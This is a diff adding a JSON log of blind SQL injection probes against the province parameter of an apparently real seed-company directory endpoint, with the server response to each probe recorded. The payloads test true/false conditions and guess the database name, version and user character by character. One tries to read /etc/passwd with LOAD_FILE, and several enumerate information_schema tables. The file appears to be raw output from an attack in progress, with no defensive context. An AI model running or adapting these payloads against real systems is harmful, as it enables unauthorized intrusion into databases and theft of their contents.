@@ -1,0 +1,82 @@
+{
+ "slice": "L",
+ "res": {
+  "FALSE": {
+   "v": "ON') OR ('1'='2",
+   "s": 200,
+   "len": 23588,
+   "dt": 1.06,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ('1'='2\",\"raOut\":[{\"SRC__key\":398,\"SRC_name\":\"Agrestal Organic Heritage Seed Co\",\"SRC_name_en\":\"Agrestal Organic Heritage Seed Co\",\"SRC_address\":\"PO Box 1694\",\"SRC_addr_en\":\"PO Box 1694\",\"SRC_city\":\"Port Elgin\",\"SRC_prov\":\"ON\",\"SRC_postcode\":\"N0H 2C0\",\"SRC_email\":\"happyplanting@agrestalseeds.com\",\"SRC_web\":\"agrestalseeds.com\",\"SRC_year_est"
+  },
+  "TRUE": {
+   "v": "ON') OR ('1'='1",
+   "s": 200,
+   "len": 97128,
+   "dt": 0.49,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ('1'='1\",\"raOut\":[{\"SRC__key\":214,\"SRC_name\":\"A'Bunadh Seeds\",\"SRC_name_en\":\"A'Bunadh Seeds\",\"SRC_address\":\"Box 127\",\"SRC_addr_en\":\"Box 127\",\"SRC_city\":\"Cherhill\",\"SRC_prov\":\"AB\",\"SRC_postcode\":\"T0E 0J0\",\"SRC_email\":\"abunadhseeds@gmail.com\",\"SRC_web\":\"www.abunadhseeds.ca\",\"SRC_year_est\":2003,\"SRC_desc_en\":\"Offering over 1500 varieties of a"
+  },
+  "dbchar": {
+   "v": "ON') OR (SUBSTRING(database(),1,1)='s",
+   "s": 200,
+   "len": 114,
+   "dt": 0.17,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR (SUBSTRING(database(),1,1)='s\",\"raOut\":[],\"raMeta\":[]}"
+  },
+  "dbchar2": {
+   "v": "ON') OR (SUBSTRING(database(),1,2)='se",
+   "s": 200,
+   "len": 115,
+   "dt": 0.16,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR (SUBSTRING(database(),1,2)='se\",\"raOut\":[],\"raMeta\":[]}"
+  },
+  "ver": {
+   "v": "ON') OR (SUBSTRING(@@version,1,1)='8",
+   "s": 200,
+   "len": 113,
+   "dt": 0.15,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR (SUBSTRING(@@version,1,1)='8\",\"raOut\":[],\"raMeta\":[]}"
+  },
+  "ver5": {
+   "v": "ON') OR (SUBSTRING(@@version,1,1)='5",
+   "s": 200,
+   "len": 113,
+   "dt": 0.15,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR (SUBSTRING(@@version,1,1)='5\",\"raOut\":[],\"raMeta\":[]}"
+  },
+  "usr": {
+   "v": "ON') OR (SUBSTRING(user(),1,4)='seed",
+   "s": 200,
+   "len": 113,
+   "dt": 0.15,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR (SUBSTRING(user(),1,4)='seed\",\"raOut\":[],\"raMeta\":[]}"
+  },
+  "filepriv": {
+   "v": "ON') OR (LOAD_FILE('/etc/passwd') IS NOT NULL",
+   "s": 200,
+   "len": 124,
+   "dt": 0.17,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR (LOAD_FILE('\\/etc\\/passwd') IS NOT NULL\",\"raOut\":[],\"raMeta\":[]}"
+  },
+  "tbl_seeds": {
+   "v": "ON') OR ((SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='seeds')>0",
+   "s": 200,
+   "len": 163,
+   "dt": 0.16,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='seeds')>0\",\"raOut\":[],\"raMeta\":[]}"
+  },
+  "tbl_config": {
+   "v": "ON') OR ((SELECT COUNT(*) FROM information_schema.tables WHERE table_name LIKE '%config%')>0",
+   "s": 200,
+   "len": 169,
+   "dt": 0.16,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT COUNT(*) FROM information_schema.tables WHERE table_name LIKE '%config%')>0\",\"raOut\":[],\"raMeta\":[]}"
+  },
+  "ntables": {
+   "v": "ON') OR ((SELECT COUNT(*) FROM information_schema.tables WHERE table_schema=database())>50)",
+   "s": 200,
+   "len": 168,
+   "dt": 0.17,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ((SELECT COUNT(*) FROM information_schema.tables WHERE table_schema=database())>50)\",\"raOut\":[],\"raMeta\":[]}"
+  }
+ }
+}
